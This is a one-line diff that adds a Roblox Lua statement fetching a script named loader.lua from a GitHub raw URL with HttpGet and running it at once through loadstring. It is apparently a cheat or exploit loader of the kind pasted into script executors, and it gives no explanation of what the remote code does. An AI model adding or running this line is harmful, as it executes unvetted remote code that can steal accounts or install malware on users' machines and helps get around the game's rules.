@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/necode102/-loader-100/refs/heads/main/loader.lua"))()
